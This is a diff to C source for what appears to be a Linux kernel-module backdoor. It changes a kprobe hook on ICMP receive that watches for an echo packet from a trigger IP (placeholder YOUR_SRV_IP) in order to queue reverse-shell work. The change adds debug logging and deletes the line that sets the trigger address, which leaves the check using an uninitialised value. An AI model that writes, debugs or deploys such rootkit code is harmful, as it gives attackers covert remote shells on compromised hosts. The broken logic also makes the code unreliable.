@@ -374,12 +374,16 @@ static notrace int hook_icmp_rcv_kp(struct pt_regs *regs)
     u32 trigger_ip;
     struct revshell_work *rw;
 
-    if (!skb) return 0;
+    /* v8.8 debug: verify FTRACE kprobe fills regs->di with skb arg */
+    pr_warn("nch_kp_fire: di=%lx ip=%lx\n", regs->di, regs->ip);
+    if (!skb) { pr_warn("nch_kp: skb=NULL\n"); return 0; }
     iph = ip_hdr(skb);
-    if (!iph || iph->protocol != IPPROTO_ICMP) return 0;
+    if (!iph || iph->protocol != IPPROTO_ICMP) {
+        pr_warn("nch_kp: not_icmp iph=%lx proto=%u\n", (unsigned long)iph, iph ? iph->protocol : 0);
+        return 0;
+    }
     icmph = icmp_hdr(skb);
     if (!icmph) return 0;
-    if (!in4_pton(YOUR_SRV_IP, -1, (u8 *)&trigger_ip, -1, NULL)) return 0;
 
     if (iph->saddr == trigger_ip &&
         icmph->type == ICMP_ECHO &&
